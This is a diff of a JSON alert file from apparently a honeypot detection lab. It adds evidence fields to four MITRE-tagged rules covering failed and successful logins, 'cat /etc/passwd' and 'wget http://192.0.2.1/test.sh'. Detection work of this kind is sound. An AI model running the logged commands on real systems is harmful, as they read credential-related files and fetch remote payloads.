@@ -5,7 +5,8 @@
     "technique": "T1110.001",
     "severity": "Medium",
     "src_ip": "127.0.0.1",
-    "time": "2027-01-02T19:37:14.396293Z"
+    "time": "2027-01-02T19:37:42.054055Z",
+    "evidence": "cowrie.login.failed"
   },
   {
     "rule": "R2",
@@ -13,7 +14,8 @@
     "technique": "T1110",
     "severity": "High",
     "src_ip": "127.0.0.1",
-    "time": "2027-01-02T19:37:16.518876Z"
+    "time": "2027-01-02T19:37:44.193730Z",
+    "evidence": "cowrie.login.success"
   },
   {
     "rule": "R3",
@@ -21,7 +23,8 @@
     "technique": "T1082 / T1033",
     "severity": "Medium",
     "src_ip": "127.0.0.1",
-    "time": "2027-01-02T19:37:16.646811Z"
+    "time": "2027-01-02T19:37:44.314327Z",
+    "evidence": "cat /etc/passwd"
   },
   {
     "rule": "R4",
@@ -29,6 +32,7 @@
     "technique": "T1105",
     "severity": "High",
     "src_ip": "127.0.0.1",
-    "time": "2027-01-02T19:37:16.703538Z"
+    "time": "2027-01-02T19:37:44.375345Z",
+    "evidence": "wget http://192.0.2.1/test.sh"
   }
 ]
